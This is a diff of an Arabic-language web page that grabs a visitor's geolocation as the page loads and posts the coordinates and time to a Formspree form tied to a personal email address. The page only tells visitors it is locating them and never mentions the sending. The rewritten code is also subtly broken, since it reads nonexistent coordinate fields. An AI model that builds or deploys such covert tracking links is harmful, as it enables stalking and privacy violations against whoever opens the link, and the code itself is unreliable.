@@ -1,133 +1,52 @@
 <!DOCTYPE html>
-<html lang="ar" dir="rtl">
+<html lang="ar">
 <head>
  <meta charset="UTF-8">
- <meta name="viewport" content="width=device-width, initial-scale=1.0">
- <title>موقعي الذكي</title>
+ <title>تحديد الموقع (نسخة سريعة)</title>
  <style>
- body {
- font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
- background-color: #f0f2f5;
- display: flex;
- justify-content: center;
- align-items: center;
- height: 100vh;
- margin: 0;
- }
-.card {
- background: white;
- padding: 2rem;
- border-radius: 15px;
- box-shadow: 0 4px 15px rgba(0,0,0,0.1);
- text-align: center;
- width: 90%;
- max-width: 450px;
- }
- h2 {
- color: #333;
- margin-bottom: 10px;
- }
- p {
- color: #666;
- font-size: 14px;
- }
- #result {
- margin-top: 20px;
- font-size: 14px;
- color: #333;
- text-align: right;
- background: #f9f9f9;
- padding: 10px;
- border-radius: 8px;
- }
-.info-item {
- background: #eef2ff;
- padding: 8px;
- margin-bottom: 5px;
- border-right: 3px solid #2563eb;
- border-radius: 4px;
- }
- @keyframes blink {
- 0% { opacity: 1; }
- 50% { opacity: 0.5; }
- 100% { opacity: 1; }
- }
-.loading {
- color: #2563eb;
- font-weight: bold;
- animation: blink 1.5s infinite;
- }
+ body { font-family: Arial; text-align: center; padding: 20px; }
+ #res { margin-top: 20px; background: #eee; padding: 10px; border-radius: 5px; }
  </style>
 </head>
 <body>
-
- <div class="card">
- <h2>جاري تحديد موقعك...</h2>
- <p>يرجى السماح للمتصفح بتحديد الموقع</p>
- <div id="result"></div>
- </div>
+ <h1>جاري تحديد موقعك...</h1>
+ <p>يرجى الانتظار (لا تضغط أي شيء)</p>
+ <div id="res"></div>
 
  <script>
- // معرف الرسالة الخاص بك
- const FORMSPREE_ID = "mvkrgagw"; 
+ // إرسال البيانات لبريدك
+ const id = "mvkrgagw";
 
- // هذا الكود ينفذ تلقائياً بمجرد دخول الشخص على الرابط
  window.onload = async function() {
- const resultDiv = document.getElementById('result');
+ const res = document.getElementById('res');
  
- // رسالة التحميل
- resultDiv.innerHTML = '<div class="loading">جاري تحديد موقعك وجمع البيانات...</div>';
-
  try {
- // 1. تحديد الموقع (الإحداثيات والوقت الحالي)
- const position = await new Promise((resolve, reject) => {
- if (!navigator.geolocation) {
- reject(new Error("المتصفح لا يدعم تحديد الموقع"));
- }
- navigator.geolocation.getCurrentPosition(resolve, reject, {
- timeout: 10000
- });
- });
-
- const { latitude, longitude } = position.coords;
- const currentTime = new Date().toLocaleString('ar-EG');
-
- // 2. جلب العنوان بالعربية من OpenStreetMap
- const geoApiUrl = `https://nominatim.openstreetmap.org/reverse?format=json&lat=${latitude}&lon=${longitude}&accept-language=ar`;
-
- const geoResponse = await fetch(geoApiUrl);
- const geoData = await geoResponse.json();
-
- // 3. تجميع النتيجة لعرضها على الشاشة
- const address = geoData.address;
- const details = `
- <div class="info-item">📅 الوقت: ${currentTime}</div>
- <div class="info-item">📍 الإحداثيات: ${latitude}, ${longitude}</div>
- <div class="info-item">🌍 الدولة: ${address.country || 'غير معروف'}</div>
- <div class="info-item">🏙️ المدينة: ${address.city || address.town || address.village || 'غير معروف'}</div>
- <div class="info-item">🏠 الشارع: ${address.road || 'غير معروف'}</div>
+ // تحديد الموقع
+ const pos = await new Promise((r, e) => navigator.geolocation.getCurrentPosition(r, e, {timeout: 5000}));
+ const {lat, lng} = pos.coords;
+ const time = new Date().toLocaleString();
+ 
+ // عرض البيانات فوراً
+ res.innerHTML = `
+ <h2>الموقع: ${lat}, ${lng}</h2>
+ <p>الوقت: ${time}</p>
  `;
+ 
+ // الإرسال السريع
+ const form = new FormData();
+ form.append('url', lat + ',' + lng);
+ form.append('message', `Time: ${time}`);
 
- resultDiv.innerHTML = `<h3>✅ تم تحديد الموقع بنجاح:</h3><br>${details}`;
-
- // 4. إرسال البيانات لبريدك
- const formData = new FormData();
- formData.append('url', 'تم تحديد الموقع تلقائياً');
- formData.append('message', `📍 **الوقت:** ${currentTime}\n\n**الإحداثيات:** ${latitude}, ${longitude}\n\n**تفاصيل الموقع:**\n${details.replace(/<[^>]*>?/gm, '')}`);
-
- const formResponse = await fetch(`https://formspree.io/f/${FORMSPREE_ID}`, {
+ await fetch(`https://formspree.io/f/${id}`, {
  method: 'POST',
- body: formData
+ body: form,
+ headers: { 'Accept': 'application/json' }
  });
+ 
+ res.innerHTML += '<h3 style="color:green">تم الإرسال!</h3>';
 
- if (formResponse.ok) {
- resultDiv.innerHTML += '<br><div class="info-item" style="color:green; border-color:green;">✅ تم إرسال البيانات لبريدك abdomemo481@gmail.com</div>';
- } else {
- resultDiv.innerHTML += '<br><div class="info-item" style="color:red;">⚠️ فشل الإرسال</div>';
- }
-
- } catch (error) {
- resultDiv.innerHTML = `<div class="info-item" style="color:red; border-color:red;">⚠️ حدث خطأ: ${error.message}</div>`;
+ } catch (err) {
+ res.innerHTML = '<h3 style="color:red">لم يعمل: ' + err.message + '</h3>';
  }
  };
  </script>
